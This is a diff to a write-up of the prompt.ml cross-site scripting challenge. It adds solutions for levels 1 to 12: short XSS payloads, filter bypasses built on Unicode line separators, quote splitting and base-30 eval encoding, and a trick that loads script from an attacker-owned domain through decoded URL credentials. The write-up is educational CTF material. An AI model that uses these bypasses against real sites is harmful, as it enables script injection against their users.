@@ -30,12 +30,12 @@ function escape(input) {
 
 ### Solutions
 
-```
+```html
 "><svg/onload=prompt(1)>
 ```
 SVG is always good for a short and crisp attack vector. This one works with **24 characters** and was found by an overwhelming amount of participants.
 
-```
+```html
 "onresize=prompt(1)>
 ```
 Not too well-known is however, that MSIE, once loaded in IE10 document mode, fires *resize*-events for almost anything in the markup tree. This allows for another shortening, down to **20 characters**.
@@ -65,7 +65,7 @@ function escape(input) {
 ```
 
 ### Solutions
-```
+```html
 <svg/onload=prompt(1) 
 ```
 
@@ -93,13 +93,13 @@ function escape(input) {
 ```
 ### Solutions
 FF and MSIE shortest solution (**29 chars**):
-```
+```html
 <svg><script>prompt&#40;1)<b>
 ```
 
 The previous vector does not work in Chrome because it requires the script closing tag.  
 The shortest solution is (**35 chars**):
-```
+```html
 <svg><script>prompt&#40;1)</script>
 ```
 
@@ -125,8 +125,9 @@ function escape(input) {
 
 ## [Level 4]
 
-Level 4 requires you to bypass the regular expression to submit an external request to execute the JavaScript. However the fundamental problem with the escape function is that it decodes the user supplied input by using decodeURIComponent function. In this case we can trick the browser into believing that the prompt.ml part belongs to the basic authentication part of the URL i.e. http://user:password/@attacker.com by supplying %2f which would be decoded to "/" because of the decodeURIComponent function hence the complete url will become -
-**http://prompt.ml%2f@attacker.com. **. 
+Level 4 requires you to bypass the regular expression to submit an external request to execute the JavaScript. However the fundamental problem with the escape function is that it decodes the user supplied input by using `decodeURIComponent` function. 
+In this case we can trick the browser into believing that the prompt.ml part belongs to the basic authentication part of the URL i.e. `http://user:password/@attacker.com` by supplying `%2f` which would be decoded to `/` because of the `decodeURIComponent` function hence the complete url will become -
+**http://prompt.ml%2f@attacker.com**. 
 
 Note: The more shorter the domain you own, the more shorter would be the solution. 
 
@@ -146,12 +147,16 @@ function escape(input) {
 ```
 
 ### Solutions
+The following solution is *21 characters* length but the record is **17 characters** that means a two characters domain for the *attacker*!  
+```
+//prompt.ml%2f@ᄒ.ws/✌
+```
 
 ### Background Info
 
 ## [Level 5]
 
-In level 5 we have bypass a regular expression that attempts to block event handlers and the closing bracket ">" so that we cannot close the existing input tag to execute js. The good thing here is that we can escape out the current attribute, also another fundamental problem with the regex is that it fails to handle multiline input. So we can inject an "on" event followed by a new line and execute javaScript. Note we cannot use autofocus keyword as its being filtered out. However, we could still use onresize event in IE. 
+In level 5 we have bypass a regular expression that attempts to block event handlers and the closing bracket ">" so that we cannot close the existing input tag to execute js. The good thing here is that we can escape out the current attribute, also another fundamental problem with the regex is that it fails to handle multiline input. So we can inject an "on" event followed by a new line and execute JavaScript. Note we cannot use autofocus keyword as its being filtered out. However, we could still use onresize event in IE. 
 
 
 ### Code
@@ -166,7 +171,7 @@ function escape(input) {
 ```
 
 ### Solutions
-```
+```html
 "onresize
 ="prompt(1)
 ```
@@ -235,28 +240,29 @@ function escape(input) {
 
 ## [Level 8]
 
-There are two challenges associated with level 8, the first is to use a valid javaScript line separator and the second associated with finding an alternative way to comment. As you may notice from the code that \r\n is being filtered out. However, the following chars are also treated as a valid line separators in javaScript. 
+There are two challenges associated with Level 8, the first is to use a valid JavaScript line separator and the second associated with finding an alternative way to comment. As you may notice from the code that `\r\n` is being filtered out.  
+However, the following chars are also treated as a valid line separators in JavaScript: 
 
-**Line Separator - \u2028**
+**[Line Separator]** - `\u2028`  
+**[Paragraph Separator]** - `\u2029`  
 
-**Paragraph Separator - \u2029**
-
-Injecting Line Separator returns the following output:
+Injecting [Line Separator] character returns the following output:
 ```
 <script>
-// console.log(”
-prompt(1)”);
+// console.log("
+prompt(1)");
 </script>
 ```
 
-The next challenge is to comment out ") associated with prompt(1) so that the javaScript could be executed. However, we "/" and "<" are being filtered out.
-According to the following spec - http://javascript.spec.whatwg.org/#comment-syntax, –> could also be used for commenting and this solves the second problem too. This forms the following syntax which indeed solves the challenge:
+The next challenge is to comment out `")` associated with prompt(1) so that the JavaScript could be executed. However, `/` and `<` are being filtered out.  
+According to the following spec - http://javascript.spec.whatwg.org/#comment-syntax, `-->` could also be used for commenting and this solves the second problem too.  
+This forms the following syntax which indeed solves the challenge:
 
 ```
 <script>
-// console.log(”
+// console.log("
 prompt(1)
-–>”);
+-->");
 </script>
 ```
 
@@ -275,12 +281,15 @@ function escape(input) {
 ```
 
 ### Solutions
-
-```
-\u2028prompt(1)\u2028–>
+This solution is **14 characters** length and is valid in Chrome and FF.
+```javascript
+[\u2028]prompt(1)[\u2028]-->
 ```
 
 ### Background Info
+[Line Separator]: http://codepoints.net/U+2028
+[Paragraph Separator]: http://codepoints.net/U+2029
+
 
 ## [Level 9]
 
@@ -302,6 +311,10 @@ function escape(input) {
 ### Background Info
 
 ## [Level 10]
+Level 10 is probably one of the easiest levels of this challenge.  
+There are two regexes to bypass: the first removes all the occurrences of `prompt` keyword, while the second removes all single quotes `'`.  
+To bypass the first regex is enough a single quote to split `prompt` keyword to `pr'ompt`, 
+this clearly is not a valid JavaScript instruction but no panic the second regex will remove the intruder character `'` giving back a valid attack vector!   
 
 ### Code
 ```javascript
@@ -318,7 +331,10 @@ function escape(input) {
 
 
 ### Solutions
-
+This is a *universal*, **10 characters** length, solution:
+```javascript
+p'rompt(1)
+```
 ### Background Info
 
 ## [Level 11]
@@ -348,6 +364,37 @@ function escape(input) {
 ### Background Info
 
 ## [Level 12]
+Level 12 is similar to Level 10 with regexes inverted, not easy as the previous one but with nice tricks.  
+The first real challenge is to bypass the `encodeURIComponent` instruction. 
+Using this function, all URI component characters like `/`, `=`, `?`, etc. are URL encoded and therefore most of attack vectors are no longer usable.  
+Anyway, dots and parentheses aren't URI special characters and they are good to create a working attack vector using the magic JavaScript function: `toString()`.  
+
+What many people ignore is that besides converting a number to string, `toString()` has an optional parameter: the **radix** `toString(radix)`. 
+This parameter allows to represent numeric values in different bases, from Binary (2) to Base36.  
+
+So the idea is: if we find a Base *large* enough to contain all characters required, we can encode our string to a number and then `eval` the result of the conversion (number > string).  
+
+So for example:  
+string `prompt` is equivalent to `1558153217` in Base36:
+* *NOTE:* `parseInt()` is the dual of `toString()`
+```javascript 
+parseInt("prompt",36); //1558153217
+```
+
+Consequently, a first valid attack vector is this long (105 chars) and **ugly** vector, where in addition to `prompt` string we concat `(1)` in order to eval properly the function:
+```javascript
+eval((1558153217).toString(36).concat(String.fromCharCode(40)).concat(1).concat(String.fromCharCode(41)))
+```
+
+**Improvements**:
+* We can put the `(1)` section just after closing the eval call, saving a bunch of chars:
+  *  `eval((1558153217).toString(36))(1)`
+* A character can be saved calling `toString` as follow:
+  +  `eval(1558153217..toString(36))(1)`
+* Another character can be saved using a different radix. Instead of Base36 it's enough Base30 to cover the space of character required. 
+In fact, in Base30 the `t` is the latest Latin letter representable:
+  +  `eval(630038579..toString(30))(1)`
+
 
 ### Code
 ```javascript
@@ -363,7 +410,16 @@ function escape(input) {
 ```
 
 ### Solutions
+Both solutions are **32 character length** and works in all browsers:
 
+```javascript
+
+eval(630038579..toString(30))(1)
+
+// Hexadecimal alternative (630038579 == 0x258da033):
+eval(0x258da033.toString(30))(1)
+
+```
 ### Background Info
 
 ## [Level 13]
